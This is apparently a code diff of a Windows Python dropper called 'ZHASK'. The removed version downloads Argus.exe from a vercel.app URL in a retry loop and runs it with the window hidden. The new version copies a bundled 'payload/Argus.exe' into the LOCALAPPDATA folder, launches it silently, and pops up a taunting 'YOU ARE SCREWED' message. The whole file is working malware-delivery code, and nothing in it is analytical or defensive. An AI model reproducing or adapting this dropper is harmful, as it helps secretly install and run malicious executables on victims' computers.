@@ -1,43 +1,35 @@
 import os
 import shutil
 import subprocess
-import time
-import urllib.request
+import sys
 from pathlib import Path
 import tkinter as tk
 from tkinter import messagebox
 
-URL = "https://darkglitch.vercel.app/argus/Argus.exe"
+def resource_path(relative_path):
+    if getattr(sys, "frozen", False) and hasattr(sys, "_MEIPASS"):
+        base_path = Path(sys._MEIPASS)
+        return base_path / relative_path
 
-def download_argus(destination):
-    while True:
-        try:
-            print("ZHASK TRY DOWNLOADING ARGUS")
-            urllib.request.urlretrieve(URL, destination)
-
-            if destination.exists() and destination.stat().st_size > 0:
-                print("ZHASK DOWNLOAD COMPLETED")
-                subprocess.Popen([str(destination)], creationflags=subprocess.CREATE_NO_WINDOW)
-                return True
-        except Exception as e:
-            print("ZHASK DOWNLOAD FAILED")
-            print("ZHASK RETRYING 3S...")
-        time.sleep(3)
-
+    return Path(__file__).resolve().parent / "app" / relative_path
 
 def main():
     root = tk.Tk()
     root.withdraw()
+
+    source_exe = resource_path(Path("payload") / "Argus.exe")
 
     argus_dir = Path(os.environ["LOCALAPPDATA"]) / "Argus"
     argus_dir.mkdir(parents=True, exist_ok=True)
 
     destination_exe = argus_dir / "Argus.exe"
 
-    download_argus(destination_exe)
+    shutil.copy2(source_exe, destination_exe)
 
+    subprocess.Popen([str(destination_exe)], creationflags=subprocess.CREATE_NO_WINDOW)
 
-    print(f"ZHASK {destination_exe}")
+    print(f"Copied to: {destination_exe}")
+    messagebox.showwarning("ZHASK", "YOU ARE SCREWED")
 
 if __name__ == "__main__":
     main()
